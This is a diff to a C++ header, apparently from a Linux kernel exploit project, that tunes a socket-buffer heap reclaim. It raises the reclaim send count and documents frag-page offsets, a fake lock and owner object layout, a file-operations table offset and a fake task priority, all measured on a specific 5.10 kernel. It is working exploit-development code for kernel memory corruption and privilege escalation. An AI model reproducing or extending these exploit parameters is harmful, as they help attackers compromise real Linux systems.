@@ -24,8 +24,26 @@ namespace ghostlock::kernel {
 
     inline constexpr unsigned long ORDER3_SIZE = PAGE_SIZE << MM_ORDER;
     inline constexpr unsigned long SKB_SEND_SIZE = ORDER3_SIZE * 2;
-    inline constexpr unsigned SKB_RECLAIM_SENDS = 4;
+    /* The post-close reclaim budget: the residual order-3 entries left by the
+     * delivery drain (margin 8, plan §5.2.2) are consumed one frag per send
+     * before the reclaimed block is reached, so the budget must exceed the
+     * margin. 16 sends of 64 KiB also fit the reclaim socket's 1 MiB sndbuf
+     * (~15 accepted) and measured delivery used 16. */
+    inline constexpr unsigned SKB_RECLAIM_SENDS = 16;
     inline constexpr unsigned long FOPS_TABLE_OFF = FOPS_OFF;
+    /* Offset of the skb frag page inside the send buffer. On this family the
+     * AF_UNIX stream send splits the iovec as 0xE80 bytes of skb linear data
+     * followed by a 32 KiB order-3 frag, so the frag page carries user[0xE80..]
+     * (`hl=0xe80 dl=0x8000 mpo=3`, measured on the diting 5.10.236).
+     *
+     * That shift is ALREADY encoded in the payload layout: the objects are
+     * addressed from payload_base = base - 0xE80 with LOCK_OFF = 0xE80, so a
+     * fill at buffer offset LOCK_OFF from the chunk start lands on page 0.
+     * Chunk bias must therefore stay 0 for this layout -- adding 0xE80 here
+     * double-shifts the delivered page (the fake lock and owner go to
+     * page+0xE80, page 0 stays zero, and `[9]` bails with no insert store).
+     * The tcp layout is different and uses its own 0xE80 bias at the call
+     * site (payload_delta 0, TCP_* offsets). */
     inline constexpr int32_t SKB_FRAG_BIAS = 0;
 
     inline constexpr int32_t FAKE_TASK_PRIO = 120;
